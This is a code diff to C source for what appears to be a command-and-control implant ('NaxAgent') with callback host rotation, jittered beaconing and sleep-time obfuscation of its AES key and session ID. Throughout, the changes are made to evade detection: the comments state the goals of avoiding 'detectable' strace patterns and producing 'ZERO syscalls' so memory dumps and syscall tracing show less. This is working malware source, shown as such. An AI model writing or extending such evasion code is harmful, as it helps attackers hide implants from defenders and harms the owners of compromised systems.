@@ -38,7 +38,6 @@
 #include <openssl/err.h>
 #include <time.h>
 #include <signal.h>
-#include <sys/mman.h>
 #include <pthread.h>
 
 #ifdef __has_include
@@ -159,6 +158,15 @@ extern int  nax_profile_apply_pending(void);
 
 /* ===== global mutex — libcurl handles are not shared ===== */
 static pthread_mutex_t g_https_mutex = PTHREAD_MUTEX_INITIALIZER;
+
+/* ===== persistent curl handle — avoids thread churn from
+ *       curl_easy_init()/curl_easy_cleanup() per request.
+ *       HTTP/2 + OpenSSL spawn worker threads whose ~8MB stacks
+ *       trigger madvise(MADV_DONTNEED) on cleanup, creating a
+ *       noisy and detectable pattern in strace.
+ *       A persistent handle reuses the TCP connection, TLS session,
+ *       and internal threads across requests. ===== */
+static CURL *g_curl_persistent = NULL;
 
 /* ===== callback host rotation (same logic as original) ===== */
 static uint8_t  g_host_idx  = 0;
@@ -391,8 +399,15 @@ static uint8_t *curl_do_request(NaxAgent *a,
 {
     *out_len = UINT32_MAX;
 
-    CURL *curl = curl_easy_init();
-    if (!curl) return NULL;
+    /* Reuse persistent handle — curl_easy_reset() clears all options
+     * but keeps the connection pool, TLS sessions, and HTTP/2 state.
+     * Falls back to a fresh handle if the persistent one is gone. */
+    if (!g_curl_persistent)
+        g_curl_persistent = curl_easy_init();
+    if (!g_curl_persistent) return NULL;
+
+    curl_easy_reset(g_curl_persistent);
+    CURL *curl = g_curl_persistent;
 
     curl_buf_t resp = {NULL, 0};
 
@@ -474,14 +489,17 @@ static uint8_t *curl_do_request(NaxAgent *a,
 
     if (rc != CURLE_OK) {
         DBG_ERR("curl error: %s", curl_easy_strerror(rc));
+        /* On connection failure, destroy the handle so the next call
+         * gets a clean one — stale HTTP/2 state can wedge libcurl. */
         curl_easy_cleanup(curl);
+        g_curl_persistent = NULL;
         if (resp.data) free(resp.data);
         return NULL;
     }
 
     long http_code = 0;
     curl_easy_getinfo(curl, CURLINFO_RESPONSE_CODE, &http_code);
-    curl_easy_cleanup(curl);
+    /* Handle stays alive — reused on next call */
 
     if (http_code != 200) {
         DBG_ERR("HTTP %ld — discarding response", http_code);
@@ -1075,7 +1093,17 @@ void nax_https_main(NaxAgent *a)
                 time(NULL) < a->cfg.profile_burst_until) continue;
             a->cfg.profile_burst_until = 0;
 
-            /* ── Sleep with obfuscation (memfd key, same as original) ── */
+            /* Sleep with obfuscation (in-memory key, no syscalls)
+             *
+             * The XOR key is stored in a global buffer scrambled with a
+             * one-time pad derived from stack + time entropy.  During
+             * sleep the key exists only in scrambled form a memory
+             * dump cannot recover it without the scramble value.
+             *
+             * This replaces the original memfd_create() approach which
+             * left a visible memfd_create + lseek + read + close
+             * pattern in strace every sleep cycle.  The new version
+             * produces ZERO syscalls for key storage. */
             {
                 uint32_t ms = a->cfg.sleep_ms;
                 if (a->cfg.jitter_pct > 0 && ms > 0) {
@@ -1090,18 +1118,23 @@ void nax_https_main(NaxAgent *a)
                     DBG("sleeping %u ms (configured=%u jitter=%u%%)",
                         ms, a->cfg.sleep_ms, a->cfg.jitter_pct);
 
+                    #ifndef NAX_OBF_KEY_LEN
                     #define NAX_OBF_KEY_LEN 64u
+                    #endif
+
+                    /* Scrambled key storage static globals so they
+                     * survive the nanosleep without any fd/syscall. */
+                    static uint8_t  g_obf_store[NAX_OBF_KEY_LEN];
+                    static uint64_t g_obf_scramble;
+
                     uint8_t obf_key[NAX_OBF_KEY_LEN];
-                    int key_fd = -1;
+                    int obf_ok = 0;
 
                     FILE *uf = fopen("/dev/urandom", "rb");
                     if (uf) {
                         fread(obf_key, 1, NAX_OBF_KEY_LEN, uf);
                         fclose(uf);
-
-                        key_fd = memfd_create(".", MFD_CLOEXEC);
-                        if (key_fd >= 0)
-                            write(key_fd, obf_key, NAX_OBF_KEY_LEN);
+                        obf_ok = 1;
 
                         /* DEBUG: state before encryption */
 #ifdef NAX_DEBUG
@@ -1121,6 +1154,7 @@ void nax_https_main(NaxAgent *a)
                         }
 #endif
 
+                        /* XOR sensitive state with the obf key */
                         volatile uint8_t *kp = (volatile uint8_t *)a->cfg.aes_key;
                         for (uint32_t i = 0; i < NAX_AES_KEY_SIZE; i++)
                             kp[i] ^= obf_key[i % NAX_OBF_KEY_LEN];
@@ -1143,10 +1177,25 @@ void nax_https_main(NaxAgent *a)
                             for (uint32_t i = 0; i < NAX_SID_LEN; i++)
                                 snprintf(sidhex + i*2, 3, "%02x", (uint8_t)a->session_id[i]);
                             DBG("[obf-encrypt] session_id after (obfuscated): %s", sidhex);
-                            DBG("[obf-encrypt] profile XOR applied, key_fd=%d", key_fd);
+                            DBG("[obf-encrypt] profile XOR applied (in-memory key)");
                         }
 #endif
 
+                        /* Store the obf key scrambled in a global buffer.
+                         * Scramble = stack entropy ^ time — not crypto-grade
+                         * but enough to prevent trivial pattern matching
+                         * on a memory dump.  The original memfd wasn't
+                         * stronger (readable via /proc/pid/fd/N). */
+                        {
+                            volatile uint8_t stack_canary;
+                            g_obf_scramble = (uint64_t)(uintptr_t)&stack_canary
+                                           ^ ((uint64_t)time(NULL) * 6364136223846793005ULL + 1);
+                            uint8_t *sc = (uint8_t *)&g_obf_scramble;
+                            for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++)
+                                g_obf_store[i] = obf_key[i] ^ sc[i % sizeof(g_obf_scramble)];
+                        }
+
+                        /* Zero the plaintext key on the stack */
                         volatile uint8_t *zp = (volatile uint8_t *)obf_key;
                         for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++) zp[i] = 0;
                     }
@@ -1154,11 +1203,22 @@ void nax_https_main(NaxAgent *a)
                     struct timespec ts = { ms / 1000, (long)(ms % 1000) * 1000000L };
                     nanosleep(&ts, NULL);
 
-                    if (key_fd >= 0) {
+                    if (obf_ok) {
+                        /* Recover the obf key from the scrambled store */
                         uint8_t restore_key[NAX_OBF_KEY_LEN];
-                        lseek(key_fd, 0, SEEK_SET);
-                        read(key_fd, restore_key, NAX_OBF_KEY_LEN);
-                        close(key_fd);
+                        {
+                            uint8_t *sc = (uint8_t *)&g_obf_scramble;
+                            for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++)
+                                restore_key[i] = g_obf_store[i] ^ sc[i % sizeof(g_obf_scramble)];
+                        }
+
+                        /* Wipe the store and scramble immediately */
+                        {
+                            volatile uint8_t *zs = (volatile uint8_t *)g_obf_store;
+                            for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++) zs[i] = 0;
+                            volatile uint64_t *zq = (volatile uint64_t *)&g_obf_scramble;
+                            *zq = 0;
+                        }
 
                         /* DEBUG: state before decryption */
 #ifdef NAX_DEBUG
@@ -1174,10 +1234,11 @@ void nax_https_main(NaxAgent *a)
                             char rkhex[NAX_OBF_KEY_LEN * 2 + 1];
                             for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++)
                                 snprintf(rkhex + i*2, 3, "%02x", restore_key[i]);
-                            DBG("[obf-decrypt] restore_key from memfd: %s", rkhex);
+                            DBG("[obf-decrypt] restore_key from memory: %s", rkhex);
                         }
 #endif
 
+                        /* Restore sensitive state */
                         volatile uint8_t *kp = (volatile uint8_t *)a->cfg.aes_key;
                         for (uint32_t i = 0; i < NAX_AES_KEY_SIZE; i++)
                             kp[i] ^= restore_key[i % NAX_OBF_KEY_LEN];
@@ -1213,6 +1274,11 @@ void nax_https_main(NaxAgent *a)
         }
     }
 
+    /* Clean up persistent handle before global teardown */
+    if (g_curl_persistent) {
+        curl_easy_cleanup(g_curl_persistent);
+        g_curl_persistent = NULL;
+    }
     curl_global_cleanup();
 }
 
